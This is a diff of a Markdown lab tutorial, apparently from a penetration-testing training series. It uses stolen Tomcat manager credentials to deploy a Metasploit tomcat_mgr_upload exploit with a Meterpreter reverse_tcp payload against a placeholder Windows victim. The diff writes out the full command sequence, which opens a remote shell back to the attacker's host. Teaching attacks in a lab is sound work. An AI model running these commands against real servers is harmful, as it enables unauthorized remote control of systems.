@@ -4,36 +4,37 @@
 [Elastic search directory traversal](elastic-search-directory-traversal)
 
 ## Intro
+Now that we have stolen the credentials for the tomcat manager we can deploy a java application on the target, ie remote code execution.
 
 ## Activity
 
+First we need to find the correct tomcat
 
+    services -S tomcat
 
-Remote code execution tomcat
-----------------------------
+Three are listed but only one has a real tomcat instance. We can try logging in to each using the browser go to:
 
-services -S tomcat
-Go to all these ports in a browser and find out which one is really our tomcat
-try using the credentials stolen in the Elastic search tutorial
+http://WINDOWS_VICTIM_IP:port
 
-now we can do remote code execution
+when you find tomcat you can try logging into the manager app using the credentials found in your stolen tomcat-users.xml
 
-search tomcat
-use exploit/multi/http/tomcat_mgr_deploy
-set target 1 (windows)
-set RPORT 8282
-set payload windows/meterpreter/reverse_tcp
-set LHOST [your ip]
+now we can do remote code execution:
 
-HMM FORBIDDEN - DIDN'T WORK
+    search tomcat
+    use exploit/multi/http/tomcat_mgr_upload
+    show targets
+    set target 1
+    set RHOST WINDOWS_VICITM_IP
+    set RPORT 8282
+    set payload windows/meterpreter/reverse_tcp
+    set LHOST [your ip]
+    set HttpUsername sploit
+    set HttpPassword sploit
+    exploit
 
-use exploit/multi/http/tomcat_mgr_upload
-set all target, payload and options
+you should now have a Meterpreter shell
 
-exploit
-
-nailed it
-
+ctrl-z to background it
 
 ## Extensions
 
